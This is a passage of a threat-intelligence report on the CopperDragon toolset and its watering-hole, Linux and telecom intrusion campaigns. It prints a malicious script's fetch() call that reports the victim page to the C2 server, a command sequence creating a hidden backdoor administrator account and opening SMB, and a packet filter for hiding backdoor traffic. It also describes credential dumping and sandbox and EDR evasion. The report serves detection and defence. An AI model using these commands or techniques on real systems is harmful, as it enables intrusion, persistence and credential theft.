-JavaScript Analysis
-
-The JavaScript injected into the compromised websites is heavily obfuscated using jsjiami, a publicly available JavaScript obfuscation service. It first checks whether the user is running Windows and, in some cases, verifies that the website’s domain matches the intended compromised domain.
-
-Figure 5 – Deobfuscated JavaScript checking if the browser is a Windows host.
-
-The script then starts a loop that repeatedly sends status-check requests to the C2 (command and control) server at /image-check?t=<datetime>. These requests are used to fingerprint the user based on IP and geolocation and determine whether to continue the attack and hijack the webpage. They also enable the threat actor to control the attack and stop displaying the fake certificate error after a successful compromise, thus reducing the likelihood of raising the user’s suspicions. If the server returns HTTP 200, the webpage is left unchanged and the user can access the website normally. If the server does not respond, the script hijacks the webpage and displays the fake certificate error.
-
-When the user clicks “Install certificate”, the script sends a POST request to the C2 server at /report-url. This request reports the click and includes the compromised website’s URL in its JSON body. At the same time, the script initiates the download of an MSI package containing the next-stage backdoor from an attacker-controlled S3 bucket.
-
-fetch(serverUrl + ""/report-url"", { method: ""POST"", headers: { ""Content-Type"": ""application/json"" }, body: JSON.stringify({ url: window.location.href }) });
-
-After the user executes the backdoor, it sends a request to the C2 server at /register-ip, indicating a successful compromise. The fake certificate error will not appear the next time the user visits the compromised website.
-
-Stage
-
-User Action
-
-Reporting
-
-1
-
-Visits compromised site
-
-JavaScript → /image-check?t=<datetime>
-
-2
-
-Clicks “Install certificate”
-
-JavaScript → /report-url
-
-3
-
-Executes backdoor
-
-Backdoor → /register-ip
-
-SquadC backdoor
-
-SquadC is a Windows backdoor written in C/C++ that provides operators with basic remote control over a compromised host. The backdoor is loaded in memory using a separate loader component that decrypts and loads it through a three-stage process. The name SquadC is derived from an internal reference left by the author in the sample:
-
-Figure 6 – Internal reference identifying the backdoor as SquadC.
-
-Depending on its configuration, the backdoor supports several flags, including one that enables checks to avoid execution in sandbox environments. These checks look for VM artifacts in the file system and Windows registry, as well as blacklisted MAC addresses and specific screen resolutions and disk sizes.
-
-As an additional measure to evade sandboxes and automated analysis, the backdoor can be configured to run only if a browser is currently running on the host. As the backdoor is downloaded through a browser during the infection, it’s expected that a browser remains open. The check is done by enumerating running process names and comparing them against a fixed list of browsers:
-
-browser_list = [chrome.exe, msedge.exe, edge.exe, firefox.exe, brave.exe]
-
-To survive host reboots, the backdoor achieves persistence by manipulating the registry Run key under a key WindowsUpdateAssist.
-
-The backdoor supports a small set of commands for command execution and file system management and serves mainly as an initial foothold in the compromised host.
-
-These commands are supported by SquadC:
-
-Command ID
-
-Description
-
-Arguments
-
-0x2
-
-Directory listing using cmd /C dir ""<path>""
-
-directory
-
-0x3
-
-Delete file
-
-filepath
-
-0x4
-
-Write data to file path
-
-filename, data
-
-0x5
-
-Execute arbitrary command with output
-
-command
-
-0x6
-
-Run systeminfo
-
-0x7
-
-Capture full-screen screenshot
-
-0x8
-
-Status check
-
-0xA
-
-Execute arbitrary command in background
-
-command
-
-Default
-
-Returns unknown command
-
-SquadC in phishing attacks
-
-While hunting for related files, we identified an additional way to distribute SquadC through spear phishing. We found a compressed archive named Strategi_AS_Referensi_April2026.rar, uploaded to VirusTotal from Indonesia which aligns with Indonesian organizations observed in watering-hole activity. The backdoor was configured to communicate with the same IP address used in the watering-hole infection chain, suggesting that both activities were linked to the same threat actor.
-
-The archive contains four files:
-
-Strategi_AS_Referensi_April2026.docx.lnk – An LNK file abusing the ftp.exe LOLBin for command execution.
-
-_rels/info.dll – A batch script executed using ftp.exe:
-
-Figure 7 – info.dll file content.
-
-_rels/.rels.log – A cab file containing the SquadC loader components:
-
-Figure 8 – SquadC loader components in the .rels.log CAB file.
-
-_rels/557.pdf – An empty file.
-
-When the LNK file is executed, it runs a series of CMD commands to extract and execute the SquadC backdoor. It also opens a decoy document, which in this case is an empty file.
-
-SilentDelivery Infrastructure
-
-The SilentDelivery operation was attributed to CopperDragon based on two primary observations:
-
-In some cases, the final payload was a variant of SparrowDoor. Even in cases involving SquadC, the DLL used to load the backdoor was previously used in the FamousSparrow toolset.
-
-The C2 infrastructure of SquadC shares several characteristics with infrastructure associated with FamousSparrow, including server layout, exposed services and ports, HTTP response banners, and reused TLS certificates.
-
-Subject: C=US ST=US L=Oregon O=VeriSign Class 3 Code Signing 2010 CA OU=VeriSign Class 3 Code Signing 2010 CA CN=VeriSign Trust Network Issuer: C=US ST=US L=Santa Clara O=McAfee, Inc. OU=McAfee, Inc. CN=McAfee, Inc. Serial Number: 0x4872589ca964eac0776b1e9617e9813cb1da49dc Not Before: 2023-04-28 11:13:39 Not After: 2024-04-27 11:13:39 Fingerprint SHA-1: 760be920fad07881b8ce9d94e074a35b4f806717
-
-TLS certificate reused across SilentDelivery and OceanGate C2 infrastructure.
-
-OceanGate: From Linux Initial Access to Domain Administrator
-
-The OceanGate operation was observed during 2025-2026 primarily targeting government organizations and critical infrastructure in Asia. Some activity was also seen in other regions. The operation followed a more common intrusion pattern, with tooling and operational TTPs (Tactics, Techniques, and Procedures) consistent with those previously reported by multiple vendors and tracked as FamousSparrow.
-
-In this attack, the threat actor operated across both Linux and Windows environments, deploying several previously unreported tools to maintain access and move across the compromised network. The operation involved extensive credential theft, lateral movement, data staging, and exfiltration of sensitive operational information. The Linux activity was particularly interesting, given the limited reporting on how the actor operates in these environments and the tools it uses.
-
-Linux operation
-
-The intrusion began with the exploitation of a vulnerable internet-facing Linux server, followed by the deployment of two new backdoors: AnnobinDoor and SparrowShell.
-
-Figure 9 – OceanGate cluster: Linux attack chain diagram.
-
-AnnobinDoor
-
-The first backdoor deployed after initial access was AnnobinDoor, a statically linked, Go-based backdoor packed with UPX and internally named annobinagent. By default, it uses WebSocket but also supports HTTP and raw TCP. Its requests include browser-like headers and standard WebSocket upgrade fields, which helps the traffic resemble legitimate application communications.
-
-The backdoor provides a broad range of remote access and pivoting capabilities, including an interactive shell, file management, SOCKS proxying, SSH tunneling, port forwarding, and reverse connections.
-
-Together, these features allow the infected Linux host to function as both a remote shell and an internal network pivot.
-
-SparrowShell
-
-Later in the attack, the actor also deployed another backdoor we named SparrowShell. SparrowShell is a modular Linux backdoor that shares significant design and code similarities with the Windows backdoor SparrowDoor. The two belong to the same cross-platform malware family, with versions developed for Linux and Windows. They share the same C2 infrastructure and RC4 decryption keys, as well as similar command-line arguments and comparable plugin-based architectures.
-
-These commands are supported by SparrowShell:
-
-Command ID
-
-Direction
-
-Description
-
-0x1001
-
-Client → C2
-
-Sends host fingerprint (OS, IPs, user, hostname, timestamp, host ID). Waits for magic value 0x11223344 to confirm the connection and mark the C2 as active.
-
-0x1002
-
-Client ︎ C2
-
-Requests a plugin module from the C2. Receives encrypted blob, decrypts it, saves to /tmp/%x, loads via dlopen, executes xmain, then deletes it from disk.
-
-0x1003
-
-Client → C2
-
-Sends additional host identifier/hash. Connection is validated based on the C2 response (0x11223344) or dropped if invalid.
-
-0x1004
-
-C2 → Client
-
-Returns current runtime configuration (228-byte structure) to the C2.
-
-0x1005
-
-C2 → Client
-
-Receives new configuration (228 bytes), encrypts it, and stores it as <executable>_ for persistence across runs.
-
-0x1006
-
-C2 → Client
-
-Removes persistence (cron/systemd), deletes binary and config, clears temp files, removes iptables rules, and terminates execution.
-
-0x1007
-
-C2 → Client
-
-Opens a local TCP listener on a specified port and bridges incoming connections to the C2 (port forwarding).
-
-0x100A
-
-C2 → Client
-
-Sends a serialized list of currently loaded plugin families and their metadata.
-
-0x100B
-
-C2 → Client
-
-No detected action; likely reserved for future use.
-
-0x100C
-
-C2 → Client
-
-Removes a loaded plugin based on its family ID.
-
-0x100D
-
-C2 → Client
-
-Establishes outbound connection to target/port and bridges it to the C2, enabling reverse tunneling.
-
-0x100E
-
-C2 → Client
-
-Disconnects from the C2 and sleeps for a specified number of minutes before reconnecting.
-
-Trojanized SSH tools
-
-A few days later, the threat actor replaced the legitimate SSH client and SSHD components on the server with Trojanized versions designed to log credentials during administrative activity. This allowed the actor to harvest credentials from multiple users and move to other Linux hosts on the network, where the same technique was used again.
-
-Public tools
-
-Besides custom tools and scripts, the threat actor also used popular publicly available tools, including FRPC and Chisel, which provided additional channels for remote access and internal pivoting. The actor also used ASimplePortScanner, an open-source Python scanner, to discover additional hosts in the network.
-
-Windows Operation
-
-Figure 10 – OceanGate: Lateral movement to Windows environment and tool deployment.
-
-After harvesting credentials from multiple users and establishing a strong foothold in the Linux environment, the actor moved into the Windows environment.
-
-The actor attempted to log in to several Windows machines over RDP, trying different passwords until it successfully authenticated with an administrator account. It then deployed a set of custom post exploitation tools before deploying the final windows backdoor a variant of SparrowDoor.
-
-CopperAdu
-
-CopperAdu is a post-exploitation tool that configures a compromised Windows host for remote administrative access, preparing it for further attacker activity.
-
-It creates a local account with hardcoded credentials, disables password expiration, and adds the account to the local Administrators group. It also modifies the registry to hide the account from the standard Windows logon interface.
-
-The tool sets LocalAccountTokenFilterPolicy to 1, allowing remote connections using local administrator accounts to retain full administrative privileges and facilitating lateral movement.
-
-Finally, CopperAdu enables the LanmanServer and LanmanWorkstation services and configures an inbound Windows Firewall rule to allow SMB traffic on TCP port 445.
-
-net user admin$ ""Admin@123456"" /add /expires:never /passwordchg:no wmic useraccount where ""Name='admin$'"" set PasswordExpires=false net localgroup administrators admin$ /add sc config LanmanServer start= auto sc start LanmanServer sc config LanmanWorkstation start= auto sc start LanmanWorkstation netsh advfirewall firewall delete rule name = ""RasiUwpApp"" netsh advfirewall firewall add rule name=""RasiUwpApp"" dir=in action=allow protocol=TCP localport=445 profile=any
-
-CopperList
-
-The actor then deployed CopperList, a Windows reconnaissance tool that collects host information, disk details, and a recursive file inventory, including file paths, sizes, and timestamps. It scans fixed drives while excluding common system and application directories, focusing on user data and potentially sensitive files. The collected information is compressed using LZNT1 and staged for exfiltration by other attacker-deployed components.
-
-Figure 11 – CopperList output on a test machine.
-
-CopperLogger
-
-On some hosts, the actor deployed CopperLogger, a Raw Input-based keylogger. It registers a hidden window (kbl) and subscribes to keyboard input events, allowing it to capture keystrokes regardless of which application is in focus.
-
-Beyond keystroke logging, the malware also collects contextual information, including:
-
-Active window titles
-
-Associated process names and paths
-
-User session context
-
-In addition, the malware monitors clipboard activity involving copying and pasting, and stores it alongside the keystroke data.
-
-CopperLsa
-
-For credential theft on Windows systems, the actor deployed CopperLsa, a tool that collects credentials directly through the Windows authentication flow. Its loader decrypts two embedded DLLs: one installs a custom LSA security package inside LSASS, while the other collects passwords, hashes, and authentication tokens from several authentication mechanisms, including NTLM and Kerberos. The stolen credentials are saved to a log file at a location chosen by the operator.
-
-Kernel-level capabilities
-
-In some cases, we observed the actor adding kernel rootkits and kernel-level access capabilities to its main backdoors: SparrowDoor for Windows and SparrowShell for Linux.
-
-SparrowShell kernel rootkit
-
-SparrowShell supports integration with an embedded kernel rootkit. When executed with the hide flag, the backdoor locates an appended encrypted blob, decrypts it, and loads it into memory as a kernel module using the init_module system call.
-
-The kernel component is a modified version of the open-source Reptile rootkit and supports capabilities such as hiding files, processes, and network activity. Communication between user space and the rootkit uses a custom ioctl interface with the ID 0x0e0e0e0e.
-
-Figure 12 – Reptile rootkit that SparrowShell is based on.
-
-Passive Sparrow backdoor
-
-Some observed versions of the Windows backdoor SparrowDoor include kernel-level packet interception capabilities, with WinDivert drivers embedded as resources for x86 and x64. WinDivert is a legitimate driver for network packet capture and manipulation, and is commonly used by utilities such as VPNs, firewalls, and tunneling applications.
-
-Figure 13 – Passive Sparrow communication scheme.
-
-The actor abused the driver to convert SparrowDoor into a passive backdoor that intercepts and manipulates packets at the kernel level, making its traffic less visible. This allows the backdoor to listen internally on one port while receiving connections through an externally accessible port, such as 443, that is already used by a legitimate service.
-
-The backdoor applies a strict filter to intercept connections from a specific source IP address to the legitimate service’s port. It manipulates the packet and rewrites the destination port to the backdoor’s internal listening port, typically a high port such as 49628. For response traffic, it rewrites the source port back to the external service port, making the responses appear to originate from the legitimate service.
-
-( (inbound and tcp.DstPort == %d // Legitimate external listening port and ip.SrcAddr == %s) or // Connections from a specific source IP (outbound and tcp.SrcPort == %d) // Backdoor's internal listening port )
-
-Incoming connections are checked for the magic value 0x11223344. Matching requests are queued for backdoor command processing, while nonmatching traffic is forwarded to the legitimate service at 127.0.0.1:<external_port>, allowing normal connections to continue functioning.
-
-Melofee
-
-While analyzing SparrowShell, we identified several similarities with the Melofee backdoor, which was first discovered in 2023. Both use similarly modified versions of the open-source Reptile rootkit and share code similarities in how they decrypt, load, and activate the rootkit. They also support the same hide and show command-line arguments for rootkit control. These similarities led some vendors to classify SparrowShell as Melofee.
-
-The connection between Melofee and CopperDragon’s SparrowShell became stronger when we analyzed Melofee samples that also shared infrastructure characteristics, particularly in their self-signed certificates. Both used certificate subject values such as Some-State and O=Internet Widgits Pty Ltd and impersonated public DNS servers in the common name (CN) field. Both also used certificates created years earlier that remained in use long after their expiration.
-
-Figure 14 – TernDoor certificate from Talos blog 2026.
-
-Figure 15 – Melofee certificate on Virus Total from 2026.
-
-Based on these findings, including code similarities and infrastructure overlaps, we assess that CopperDragon is also involved in maintaining and supplying Melofee variants.
-
-DarkWire: Compromising Telecommunications Providers
-
-Figure 16 – DarkWire toolset.
-
-In mid-2025, we identified a new wave of activity, tracked as DarkWire. While initially concentrated in Latin America, more recent intrusions suggest expansion beyond the region. Victimology indicates a clear focus on telecommunications operators and government entities, including at least three major telecom providers in the region, as well as the foreign affairs and justice sectors.
-
-Throughout our investigation, we uncovered multiple custom tools, suggesting the actor maintains a broader proprietary toolkit. The actor deployed two newly identified backdoors, which we named CopperDoor and CopperDNS. These appear to function as the group’s primary implants and may have replaced the SparrowDoor family.
-
-Beyond these backdoors, the actor was observed deploying several additional custom tools, including proxy utilities such as CopperProxy and PyProxy, as well as CopperLsass, a dedicated module used to dump the LSASS process for credential harvesting. Most of the post exploitation tools including the new backdoors were loaded by a unique loader we named CopperLoader.
-
-Alongside these tools, the operators also employed publicly available software, such as SoftEther VPN renamed to names like vmtoolsd.exe and csrss.exe. For lateral movement, they transferred files over SMB and executed remote commands via WMI, using wmiexec.
-
-CopperLoader
-
-CopperLoader is a reflective loader typically deployed through DLL sideloading. It consists of position-independent shellcode written into a modified version of the original DLL being hijacked. In some cases, CopperLoader was not the initial sideloaded component, but arrived as a second-stage shellcode payload delivered by another shellcode loader.
-
-CopperLoader loads an encrypted next-stage PE module from a .dat file in its directory. These files contain the next-stage module in encrypted form. While the exact layout varies across samples, a consistent set of embedded headers provides the information needed to process each payload: module length, RC4 decryption key, and in some cases, the backdoor configuration.
-
-The MZ and PE signatures were removed in the decrypted module, hindering memory scanning and automated extraction.
-
-We observed CopperLoader delivering four unique tools: CopperDoor, CopperDNS, CopperProxy, and CopperLsass.
-
-CopperDoor & CopperDNS
-
-The main backdoor used in the DarkWire operation was CopperDoor, a newly identified advanced modular backdoor that resides entirely in memory. CopperDoor uses some novel techniques such as call stack spoofing and gadget-based execution for EDR evasions. The malware, also known as SparroWocky, was recently analyzed in depth by ESET as part of its research into FamousSparrow activity.
-
-Alongside CopperDoor, we also observed a variant of the backdoor that communicates through DNS tunneling using MX queries, which we named CopperDNS.
-
-Figure 17 – DNS Tunneling send flow in CopperDNS.
-
-CopperProxy & PyProxy
-
-CopperProxy is a SOCKS5 proxy tool. It accepts an IP address and TCP port as command-line arguments, configures a Windows Firewall rule named ss1 for the specified port, and listens for incoming connections, supporting up to 300 concurrent clients. For each connection, it handles SOCKS5 negotiation, connects to the requested destination, and relays traffic in both directions.
-
-PyProxy is a lightweight UDP relay written in Python and packaged as a standalone executable using PyInstaller. It listens on a fixed local UDP port and relays traffic in both directions between local clients and a hardcoded remote IP address and port.
-
-Figure 18 – Decompiled PyProxy python code.
-
-CopperLsass
-
-CopperLsass is a DLL module that loads a component named slave.dll into LSASS by registering it as a security package through RPC. Once inside LSASS, slave.dll uses the Windows library comsvcs.dll and a helper DLL, dep.dll to create a full LSASS memory dump, encrypt it using a custom SUB-XOR-ADD algorithm, and delete the original dump. In observed intrusions, the encrypted file was renamed to 1.png before exfiltration to resemble an image file.
-
-Execution and Staging
-
-The operation heavily relies on DLL sideloading as a primary execution technique, often abusing executables that are not widely observed among other threat actors in the wild.
-
-The executables we observed in use include:
-
-DLL Name
-
-Original EXE Name
-
-ncpmif32.dll
-
-ncptrcw.exe
-
-winfsp.dll
-
-fsptool.exe
-
-libvlccore.dll
-
-vlc.exe
-
-DukeQt.dll
-
-gethwid.exe
-
-zCrashReport64.dll
-
-zCrashReport64.exe
-
-To minimize their footprint, the operators deliberately avoided creating new directories on disk, instead placing their tools within existing system paths.
-
-The file paths we observed in use:
-
-Path
-
-C:\Program Files\7-Zip\Lang
-
-C:\Windows\debug
-
-C:\Windows\System32
-
-C:\ProgramData\vmware\logs
-
-C:\ProgramData\Oracle\Java
-
-C:\ProgramData\USOShared
-
-C:\ProgramData\Waves
-
-DarkWire Infrastructure
-
-CopperDoor infrastructure demonstrated a higher level of operational security. The associated IP addresses were distributed across a variety of autonomous systems. These servers typically exposed port 443, with communications conducted over raw TCP encapsulated in TLS instead of standard HTTPS. In several cases, the TLS certificates deployed on these C2 servers contained Common Name (CN) values that closely mimic domains associated with the targeted victim organizations.
-
-ASN
-
-AS-VULTR, US (AS20473)
-
-KAOPU-HK Kaopu Cloud HK Limited, HK (AS138915)
-
-LATITUDE-SH (AS396356)
-
-XNNET, US (AS6134)
-
-CDNEXT, GB (AS212238)
-
-ONEPROVIDER-AS BrainStorm Network, Inc, CA (AS136258)
-
-In contrast, infrastructure linked to CopperDNS, which functions as a DNS tunneling C2 channel, consisted primarily of Windows-based hosts. These systems were consistently hosted within AS20473, AS-VULTR, exposed high-numbered ports (most commonly 6532), and reused a distinctive TLS certificate (SHA-256: ee4a8b81fe3864582efc27a77f806990e2602dcc36447ddda4b3a230a473d575) across multiple nodes.
-
-Subject: CN=8.8.8.8 Issuer: CN=8.8.8.8 Serial Number: 0x20a61422b0352cfc9ef688dc800bcdf810f1fe7d Not Before: 2025-07-16T03:10:29 Not After: 2026-07-16T03:10:29 Fingerprint SHA-1: de32c58a8087cc4f24b9eb65c8ff4516f0f65f13
-
-An additional pattern we observed across both infrastructures is geographic alignment with target regions. Most IP addresses were located in Latin America, often within the same country as the victim organization. This proximity likely helps the malicious traffic blend in with legitimate network activity and reduces the chances of detection.
-
-DarkWire Attribution
-
-We did not identify direct code similarities in DarkWire cluster with other tools in the CopperDragon toolset aside from general design patterns. However, we found an infrastructure link to a previous report on FamousSparrow activity. The domain amelicen[.]com was reported as a SparrowDoor C2 server, and our telemetry showed that the same domain was also part of the CopperDNS infrastructure.
-
-We also observed VirusTotal submitters uploading files related to both SparrowDoor and DarkWire around the same time, suggesting that these tools may have been used in the same attack. In a recent report, ESET also observed that SparrowDoor was replaced on compromised hosts by CopperDoor (AKA SparroWocky), further strengthening the connection we identified.
-
-Summary
-
-CopperDragon is an entity we track as a possible digital quartermaster supporting several China-nexus threat actors that use the cross-platform Sparrow framework.
-
-We identified at least three activity clusters, each using its own main backdoor and targeting different regions and organizations:
-
-SilentDelivery – Uses the newly discovered SquadC along with a variant of SparrowDoor in watering-hole attacks across Europe and Asia.
-
-OceanGate – Operates primarily in Asia, uses a variant of SparrowDoor and SparrowShell, and shows possible links to Melofee.
-
-DarkWire – Targets telecommunications operators and government organizations in Latin America and uses the new CopperDoor and CopperDNS backdoors.
-
-These findings provide a foundation for understanding CopperDragon’s potential users and more precise tracking of activity previously grouped under the FamousSparrow umbrella. In the highly interconnected China-nexus threat ecosystem, shared malware and infrastructure can blur the boundaries between operators and campaigns. However, the use of the same backdoor or C2 infrastructure does not necessarily mean that two intrusions were conducted by the same actor.
-
-Technical Appendix
-
-Full list of tools:
-
-Tool
-
-Platform
-
-Purpose
-
-CopperLoader
-
-Windows
-
-DLL loader that de [truncated for CSV - full text is in the JSON export]"
